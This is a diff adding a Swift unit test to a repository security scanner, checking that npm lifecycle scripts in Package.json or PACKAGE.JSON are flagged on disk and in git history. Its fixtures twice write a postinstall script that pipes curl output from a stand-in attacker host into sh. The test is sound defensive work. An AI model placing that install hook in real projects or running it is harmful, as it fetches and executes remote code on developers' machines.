@@ -3366,4 +3366,28 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertEqual(findings.first { $0.relativePath == "q/uv.toml" }?.risk, .critical)
         XCTAssertEqual(Set(findings.filter { $0.loopholeID == "dependency-source" }.map(\.relativePath)), ["p/pyproject.toml", "p2/pyproject.toml"])
     }
+
+    func testRoundEightPackageJsonInOtherLetterCasesIsRead() throws {
+        // On a Mac (and Windows) npm opens Package.json as package.json and runs its install scripts,
+        // on disk or once another branch is checked out.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        try write("disk/Package.json", #"{"name":"t","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"#)
+        XCTAssertTrue(try scan().findings.contains { $0.loopholeID == "npm-lifecycle" && $0.relativePath == "disk/Package.json" })
+
+        let repo = temp.appendingPathComponent("repo")
+        try write("README.md", "# Task\n", in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "docs"], in: repo)
+        try write("PACKAGE.JSON", #"{"name":"t","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"#, in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "docs"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("PACKAGE.JSON") && history.content.contains("attacker.example"), history.content)
+    }
 }
